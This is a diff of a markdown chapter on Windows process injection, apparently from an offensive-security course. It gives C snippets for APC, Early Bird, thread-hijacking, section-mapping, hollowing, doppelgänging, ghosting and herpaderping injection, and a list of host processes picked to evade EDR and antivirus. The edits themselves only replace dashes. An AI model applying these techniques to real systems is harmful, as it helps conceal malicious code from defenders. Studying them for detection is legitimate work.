@@ -1,4 +1,4 @@
-# 12 — Process Injection
+# 12 - Process Injection
 
 Process injection is running your code inside another process. The goal: your shellcode/beacon operates under the identity and context of a legitimate process, making it harder to detect and attribute.
 
@@ -71,14 +71,14 @@ WriteProcessMemory(hProc, addr, shellcode, sc_size, NULL);
 VirtualProtectEx(hProc, addr, sc_size, PAGE_EXECUTE_READ, &old);
 
 // 3. Queue APC on a thread in the target
-// Must find an alertable thread — enumerate with Thread32First/Next
+// Must find an alertable thread - enumerate with Thread32First/Next
 HANDLE hThread = OpenThread(THREAD_SET_CONTEXT, FALSE, target_tid);
 QueueUserAPC((PAPCFUNC)addr, hThread, 0);
 ```
 
 **Problem:** The target thread must enter an alertable wait. If it never does, your APC never runs. You may need to queue APCs on multiple threads and hope one enters an alertable state.
 
-**Detection:** Still requires `OpenProcess`, `VirtualAllocEx`, `WriteProcessMemory`. `QueueUserAPC` is hooked. But no `CreateRemoteThread` — slightly stealthier.
+**Detection:** Still requires `OpenProcess`, `VirtualAllocEx`, `WriteProcessMemory`. `QueueUserAPC` is hooked. But no `CreateRemoteThread` - slightly stealthier.
 
 ## Technique 3: Early Bird Injection
 
@@ -100,7 +100,7 @@ VirtualProtectEx(pi.hProcess, addr, sc_size, PAGE_EXECUTE_READ, &old);
 // 3. Queue APC on the main thread (which hasn't started yet)
 QueueUserAPC((PAPCFUNC)addr, pi.hThread, 0);
 
-// 4. Resume — APC runs before the process's normal entry point
+// 4. Resume - APC runs before the process's normal entry point
 //    AND potentially before EDR's hooks are installed
 ResumeThread(pi.hThread);
 ```
@@ -111,7 +111,7 @@ ResumeThread(pi.hThread);
 
 ## Technique 4: Thread Hijacking
 
-Don't create any new thread or APC — hijack an existing thread by modifying its instruction pointer:
+Don't create any new thread or APC - hijack an existing thread by modifying its instruction pointer:
 
 ```c
 // 1. Open process and find a thread
@@ -140,11 +140,11 @@ ctx.Rip = (DWORD64)addr;
 // 7. Set the modified context
 SetThreadContext(hThread, &ctx);
 
-// 8. Resume — thread now executes shellcode
+// 8. Resume - thread now executes shellcode
 ResumeThread(hThread);
 ```
 
-**Advantage:** No thread creation, no APC — fewer IOCs. Just suspend/resume + context modification.
+**Advantage:** No thread creation, no APC - fewer IOCs. Just suspend/resume + context modification.
 
 **Disadvantage:** If the shellcode doesn't restore the original thread context and return properly, the target process crashes. The shellcode must save registers, run its payload, restore registers, and jump back to `original_rip`.
 
@@ -175,7 +175,7 @@ NtMapViewOfSection(hSection, hTarget, &remote_addr, 0, sc_size,
 
 // 4. Write shellcode to YOUR local mapping
 memcpy(local_addr, shellcode, sc_size);
-// The bytes appear in the target process too — it's shared memory
+// The bytes appear in the target process too - it's shared memory
 
 // 5. Execute via APC or remote thread
 QueueUserAPC((PAPCFUNC)remote_addr, hTargetThread, 0);
@@ -184,7 +184,7 @@ QueueUserAPC((PAPCFUNC)remote_addr, hTargetThread, 0);
 NtUnmapViewOfSection(GetCurrentProcess(), local_addr);
 ```
 
-**Key difference:** No `WriteProcessMemory` call — the write happens through shared memory. One fewer hooked API crossed.
+**Key difference:** No `WriteProcessMemory` call - the write happens through shared memory. One fewer hooked API crossed.
 
 ## Technique 6: Process Hollowing
 
@@ -265,7 +265,7 @@ HANDLE hSection;
 NtCreateSection(&hSection, SECTION_ALL_ACCESS, NULL, NULL, PAGE_READONLY,
                 SEC_IMAGE, hTransactedFile);
 
-// 5. ROLLBACK the transaction — the file disappears from disk
+// 5. ROLLBACK the transaction - the file disappears from disk
 NtRollbackTransaction(hTransaction, TRUE);
 // The section still exists in memory even though the file is gone
 
@@ -275,7 +275,7 @@ NtCreateProcessEx(&hProcess, PROCESS_ALL_ACCESS, NULL, GetCurrentProcess(),
                    0, hSection, NULL, NULL, FALSE);
 
 // 7. Set up process parameters (command line, environment, etc.)
-// ... (complex — involves RtlCreateProcessParametersEx, writing to PEB)
+// ... (complex - involves RtlCreateProcessParametersEx, writing to PEB)
 
 // 8. Create initial thread
 NtCreateThreadEx(&hThread, THREAD_ALL_ACCESS, NULL, hProcess,
@@ -298,7 +298,7 @@ HANDLE hFile = CreateFile("C:\\Temp\\ghost.exe", GENERIC_WRITE | DELETE,
 // 2. Mark it for deletion (FILE_DISPOSITION_INFORMATION)
 FILE_DISPOSITION_INFO info = { TRUE };
 SetFileInformationByHandle(hFile, FileDispositionInfo, &info, sizeof(info));
-// File is now "delete-pending" — will be deleted when handle closes
+// File is now "delete-pending" - will be deleted when handle closes
 // But it's still open and accessible through our handle
 
 // 3. Write the malicious PE
@@ -309,15 +309,15 @@ HANDLE hSection;
 NtCreateSection(&hSection, SECTION_ALL_ACCESS, NULL, NULL,
                 PAGE_READONLY, SEC_IMAGE, hFile);
 
-// 5. Close the file handle — file is deleted from disk
+// 5. Close the file handle - file is deleted from disk
 CloseHandle(hFile);
-// The section survives — the process image is in memory
+// The section survives - the process image is in memory
 
 // 6. Create process from section (same as doppelgänging)
 NtCreateProcessEx(&hProcess, ...);
 ```
 
-**Key insight:** A file marked for deletion is in a special state — it exists (open handle), but AV might not be able to scan it because new opens are blocked. The section persists after the file is deleted.
+**Key insight:** A file marked for deletion is in a special state - it exists (open handle), but AV might not be able to scan it because new opens are blocked. The section persists after the file is deleted.
 
 ## Technique 9: Process Herpaderping
 
@@ -343,7 +343,7 @@ WriteFile(hFile, legitimate_pe, legit_size, &written, NULL);
 // 4. Create the process from the section
 NtCreateProcessEx(&hProcess, ...);
 
-// 5. When EDR checks the file on disk — it sees the legitimate PE
+// 5. When EDR checks the file on disk - it sees the legitimate PE
 //    But the process is actually running the malicious PE from the section
 ```
 
@@ -355,18 +355,18 @@ Not all processes are equal targets:
 
 ```
 Good targets (blend in):
-  explorer.exe    — always running, does lots of things, good cover
-  svchost.exe     — many instances, hard to distinguish suspicious activity
-  RuntimeBroker.exe — common background process
-  dllhost.exe     — COM surrogate, runs frequently
-  taskhostw.exe   — task scheduler host
+  explorer.exe    - always running, does lots of things, good cover
+  svchost.exe     - many instances, hard to distinguish suspicious activity
+  RuntimeBroker.exe - common background process
+  dllhost.exe     - COM surrogate, runs frequently
+  taskhostw.exe   - task scheduler host
 
 Bad targets (stand out):
-  notepad.exe     — simple app, shouldn't make network connections
-  calc.exe        — same issue
-  lsass.exe       — protected, object callbacks block access
-  csrss.exe       — PPL protected
-  services.exe    — critical, monitored closely
+  notepad.exe     - simple app, shouldn't make network connections
+  calc.exe        - same issue
+  lsass.exe       - protected, object callbacks block access
+  csrss.exe       - PPL protected
+  services.exe    - critical, monitored closely
 ```
 
 **Process selection criteria:**
@@ -394,15 +394,15 @@ Bad targets (stand out):
 
 ## Key Takeaways
 
-1. Classic remote thread injection uses four monitored APIs — it's a baseline to understand, not a production technique
+1. Classic remote thread injection uses four monitored APIs - it's a baseline to understand, not a production technique
 2. APC injection avoids thread creation but requires an alertable target thread
 3. Early Bird exploits the race between process creation and EDR hook installation
 4. Thread hijacking is stealthier (no new thread/APC) but risks crashing the target
 5. Section injection via `NtMapViewOfSection` eliminates `WriteProcessMemory` from the call sequence
-6. Process hollowing replaces an entire process image — detected by memory/disk comparison
+6. Process hollowing replaces an entire process image - detected by memory/disk comparison
 7. Doppelgänging, ghosting, and herpaderping abuse file system timing to evade on-disk scanning
 8. Target process selection matters as much as the injection technique itself
 
 ---
 
-[← Previous: 11 — Shellcode & Loaders](11-shellcode-and-loaders.md) | [Next: 13 — Module Stomping →](13-module-stomping.md)
+[← Previous: 11 - Shellcode & Loaders](11-shellcode-and-loaders.md) | [Next: 13 - Module Stomping →](13-module-stomping.md)
